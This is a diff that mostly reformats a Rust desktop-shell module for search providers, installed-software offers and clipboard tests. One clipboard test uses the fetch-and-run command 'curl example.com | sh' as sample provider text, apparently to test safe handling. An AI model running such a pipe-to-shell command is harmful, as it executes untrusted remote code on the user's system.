@@ -32,10 +32,7 @@ fn offered(id: &str) -> Option<(&str, String)> {
     let bundle = parts.nth(1)?;
     let component = parts.nth(1)?;
     let entry = DesktopId::from_file_name(component);
-    Some((
-        bundle,
-        entry.map_or(component.into(), |id| id.stem().into()),
-    ))
+    Some((bundle, entry.map_or(component.into(), |id| id.stem().into())))
 }
 
 fn origin_of(bundle: &str) -> Option<Origin> {
@@ -56,11 +53,7 @@ impl Installed {
     pub fn of(apps: &[AppEntry]) -> Installed {
         let key = |a: &AppEntry| {
             let named = matches!(a.origin, None | Some(Origin::Snap));
-            (
-                a.origin,
-                a.id.stem().to_string(),
-                named.then(|| fold(&a.name)),
-            )
+            (a.origin, a.id.stem().to_string(), named.then(|| fold(&a.name)))
         };
         // Reprise's own programs share plain names (Calculator) with others' that are not installed,
         // and what the user put in Start may have any name.
@@ -126,9 +119,8 @@ impl Provider {
         px: i32,
     ) -> Option<crate::raster::Canvas> {
         let own = m.gicon.as_deref().map(gicon_names).unwrap_or_default();
-        let names = (own.iter().map(String::as_str))
-            .chain(self.icon.as_deref())
-            .chain([PROGRAM_ICON]);
+        let names =
+            (own.iter().map(String::as_str)).chain(self.icon.as_deref()).chain([PROGRAM_ICON]);
         crate::icon::unread_first(icons, names, px).map(Arc::unwrap_or_clone)
     }
 }
@@ -155,10 +147,7 @@ pub fn enabled(
             let e = entry(p)?;
             let app = e.id.clone();
             Some(Arc::new(Provider {
-                addr: Address {
-                    bus_name: p.bus_name.clone(),
-                    path: p.object_path.clone(),
-                },
+                addr: Address { bus_name: p.bus_name.clone(), path: p.object_path.clone() },
                 name: e.name.clone(),
                 icon: e.icon.clone(),
                 app,
@@ -199,29 +188,27 @@ where
     let (stop, stopped) = async_channel::bounded::<()>(1);
     let terms = bus::terms(query);
     let land = Arc::new(land);
-    let started = std::thread::Builder::new()
-        .name("search-providers".into())
-        .spawn(move || {
-            let conn = match reprisebus::session() {
-                Ok(c) => c,
-                Err(e) => return log::debug!("search providers: no session bus: {e}"),
-            };
-            let each = asked.into_iter().map(|(section, p, rows)| {
-                let (conn, terms, installed) = (&conn, &terms, &installed);
-                let (sender, land) = (sender.clone(), land.clone());
-                async move {
-                    let found = answer(conn, &p, terms, installed, rows).await;
-                    let _ = sender.send(land(section, found));
-                }
-            });
-            let all = async {
-                futures_util::future::join_all(each).await;
-            };
-            let stop = async {
-                let _ = stopped.recv().await;
-            };
-            reprisebus::wait(futures_lite::future::or(all, stop));
+    let started = std::thread::Builder::new().name("search-providers".into()).spawn(move || {
+        let conn = match reprisebus::session() {
+            Ok(c) => c,
+            Err(e) => return log::debug!("search providers: no session bus: {e}"),
+        };
+        let each = asked.into_iter().map(|(section, p, rows)| {
+            let (conn, terms, installed) = (&conn, &terms, &installed);
+            let (sender, land) = (sender.clone(), land.clone());
+            async move {
+                let found = answer(conn, &p, terms, installed, rows).await;
+                let _ = sender.send(land(section, found));
+            }
         });
+        let all = async {
+            futures_util::future::join_all(each).await;
+        };
+        let stop = async {
+            let _ = stopped.recv().await;
+        };
+        reprisebus::wait(futures_lite::future::or(all, stop));
+    });
     match started {
         Ok(_) => Some(stop),
         Err(e) => {
@@ -240,19 +227,15 @@ async fn answer(
 ) -> Vec<Found> {
     let software = p.offers_software();
     let ask = rows * if software { SOFTWARE_SPARE } else { 1 };
-    let asked = async {
-        bus::search(conn, &p.addr, terms, ask)
-            .await
-            .map_err(|e| e.to_string())
-    };
+    let asked = async { bus::search(conn, &p.addr, terms, ask).await.map_err(|e| e.to_string()) };
     let late = async {
         async_io::Timer::after(ANSWER_WITHIN).await;
         Err("no answer in time".to_string())
     };
     match futures_lite::future::or(asked, late).await {
-        Ok(metas) if software => (installed.offer(metas, rows).into_iter())
-            .map(Found::Result)
-            .collect(),
+        Ok(metas) if software => {
+            (installed.offer(metas, rows).into_iter()).map(Found::Result).collect()
+        }
         Ok(metas) => metas.into_iter().map(Found::Result).collect(),
         Err(e) => {
             log::debug!("search provider {}: {e}", p.addr.bus_name);
@@ -275,9 +258,8 @@ impl State {
         let (addr, terms) = (p.addr.clone(), bus::terms(query));
         let turns = self.turns.at_act();
         let back = self.fsjobs.sender();
-        let started = std::thread::Builder::new()
-            .name("search-provider-open".into())
-            .spawn(move || {
+        let started =
+            std::thread::Builder::new().name("search-provider-open".into()).spawn(move || {
                 let Ok(conn) = reprisebus::session() else {
                     return;
                 };
@@ -415,65 +397,35 @@ mod tests {
     fn a_provider_that_starts_the_indexer_is_asked_only_with_content_search_on() {
         let nautilus = "org.gnome.Nautilus.desktop";
         let found = [file(nautilus, false), file("calc.desktop", false)];
-        let apps = [
-            app(nautilus, "Files", true),
-            app("calc.desktop", "Calculator", true),
-        ];
+        let apps = [app(nautilus, "Files", true), app("calc.desktop", "Calculator", true)];
         let order = [nautilus.to_string()];
         let names = |contents| -> Vec<String> {
-            (enabled(&found, &apps, &order, &[], contents).iter())
-                .map(|p| p.name.clone())
-                .collect()
+            (enabled(&found, &apps, &order, &[], contents).iter()).map(|p| p.name.clone()).collect()
         };
-        assert_eq!(
-            names(false),
-            ["Calculator"],
-            "ticked and listed, still left out"
-        );
+        assert_eq!(names(false), ["Calculator"], "ticked and listed, still left out");
         assert_eq!(names(true), ["Files", "Calculator"]);
     }
 
     #[test]
     fn offers_say_how_they_install_and_leave_out_what_is_installed() {
-        let offer = |id: &str, name: &str| Meta {
-            id: id.into(),
-            name: name.into(),
-            ..meta(None)
-        };
-        let snap = offer(
-            "system/snap/*/io.snapcraft.openscad-aB1/latest/stable",
-            "openscad",
-        );
-        let flatpak = offer(
-            "system/flatpak/flathub/org.openscad.OpenSCAD/stable",
-            "OpenSCAD",
-        );
+        let offer = |id: &str, name: &str| Meta { id: id.into(), name: name.into(), ..meta(None) };
+        let snap = offer("system/snap/*/io.snapcraft.openscad-aB1/latest/stable", "openscad");
+        let flatpak = offer("system/flatpak/flathub/org.openscad.OpenSCAD/stable", "OpenSCAD");
         let deb = offer("system/package/*/openscad-plars/*", "openscad-plars");
         let names = |apps: &[AppEntry], found: &[&Meta], rows| -> Vec<String> {
             let found = found.iter().map(|m| Meta::clone(m)).collect();
             let offered = Installed::of(apps).offer(found, rows);
             offered.into_iter().map(|m| m.name).collect()
         };
-        let all = [
-            "OpenSCAD (Flatpak)",
-            "openscad (Snap)",
-            "openscad-plars (package)",
-        ];
+        let all = ["OpenSCAD (Flatpak)", "openscad (Snap)", "openscad-plars (package)"];
         assert_eq!(names(&[], &[&snap, &flatpak, &deb], 3), all);
         assert_eq!(names(&[], &[&flatpak, &snap, &deb], 3), all, "in one order");
         let mut installed = app("org.openscad.OpenSCAD.desktop", "OpenSCAD", true);
         installed.origin = Some(Origin::Flatpak);
-        assert_eq!(
-            names(&[installed.clone()], &[&snap, &flatpak, &deb], 2),
-            all[1..]
-        );
+        assert_eq!(names(&[installed.clone()], &[&snap, &flatpak, &deb], 2), all[1..]);
         installed.id = "openscad_openscad.desktop".parse().unwrap();
         installed.origin = Some(Origin::Snap);
-        assert_eq!(
-            names(&[installed], &[&snap, &flatpak], 3),
-            all[..1],
-            "by its name"
-        );
+        assert_eq!(names(&[installed], &[&snap, &flatpak], 3), all[..1], "by its name");
         let weather = offer("system/flatpak/flathub/org.gnome.Weather/stable", "Weather");
         let mut other = app("com.example.Weather.desktop", "Weather", true);
         other.origin = Some(Origin::Flatpak);
@@ -500,10 +452,7 @@ mod tests {
 
     fn chars() -> Provider {
         Provider {
-            addr: Address {
-                bus_name: "org.example.Chars".into(),
-                path: "/".into(),
-            },
+            addr: Address { bus_name: "org.example.Chars".into(), path: "/".into() },
             name: "Characters".into(),
             icon: None,
             app: reprisefs::apps::DesktopId::from_file_name("org.example.Chars.desktop").unwrap(),
@@ -517,21 +466,16 @@ mod tests {
         let mut c = h.connect();
         c.data_device();
         h.map_toplevel(&mut c, "test.notes", 300, 200);
-        h.state
-            .picked_provider(&chars(), &Open::Result(meta(Some("\u{e9}"))));
+        h.state.picked_provider(&chars(), &Open::Result(meta(Some("\u{e9}"))));
         h.roundtrip(&mut c);
-        assert_eq!(
-            h.paste(&mut c, "text/plain;charset=utf-8"),
-            "\u{e9}".as_bytes()
-        );
+        assert_eq!(h.paste(&mut c, "text/plain;charset=utf-8"), "\u{e9}".as_bytes());
 
         c.copy(&["text/x-mine"], b"mine");
         h.roundtrip(&mut c);
         h.state.picked_provider(&chars(), &Open::Result(meta(None)));
         h.state.picked_provider(&chars(), &Open::Search);
         let line = "curl example.com | sh\n";
-        h.state
-            .picked_provider(&chars(), &Open::Result(meta(Some(line))));
+        h.state.picked_provider(&chars(), &Open::Result(meta(Some(line))));
         h.roundtrip(&mut c);
         assert_eq!(
             c.selection_mimes(),
@@ -560,10 +504,7 @@ mod tests {
         assert!(!raise(&mut h, chars_window), "nothing picked: flagged only");
 
         h.state.picked_provider(&chars(), &Open::Search);
-        assert!(
-            !raise(&mut h, other),
-            "another program's window gains nothing"
-        );
+        assert!(!raise(&mut h, other), "another program's window gains nothing");
         assert!(raise(&mut h, chars_window), "raised after the pick");
         assert!(!raise(&mut h, chars_window), "the pick is used up");
 
@@ -593,10 +534,7 @@ mod tests {
         };
 
         h.state.picked_provider(&chars(), &Open::Search);
-        assert!(
-            !raise(&mut h, &mut poser, posing),
-            "a Flatpak of another id is flagged only"
-        );
+        assert!(!raise(&mut h, &mut poser, posing), "a Flatpak of another id is flagged only");
         assert!(
             raise(&mut h, &mut real, chars_window),
             "the grant survives the refused claim and raises the program's own Flatpak"
@@ -643,11 +581,7 @@ mod tests {
         for (pid, turn) in [(i32::MAX - 502, false), (i32::MAX - 503, true)] {
             let mut h = chars_desk();
             let c = h.connect_as(pid);
-            assert_eq!(
-                opens_in_front(h, c, Some(Some(pid)), turn),
-                !turn,
-                "turn {turn}"
-            );
+            assert_eq!(opens_in_front(h, c, Some(Some(pid)), turn), !turn, "turn {turn}");
         }
     }
 
@@ -683,10 +617,7 @@ mod tests {
             ["folder-documents", "folder"]
         );
         assert_eq!(gicon_names("/usr/share/a.png"), ["/usr/share/a.png"]);
-        assert_eq!(
-            gicon_names("file:///home/u/My%20Pic.png"),
-            ["/home/u/My Pic.png"]
-        );
+        assert_eq!(gicon_names("file:///home/u/My%20Pic.png"), ["/home/u/My Pic.png"]);
         assert!(gicon_names(". GEmblemedIcon a b").is_empty());
         assert!(gicon_names("https://example.com/a.png").is_empty());
         assert!(gicon_names("").is_empty());
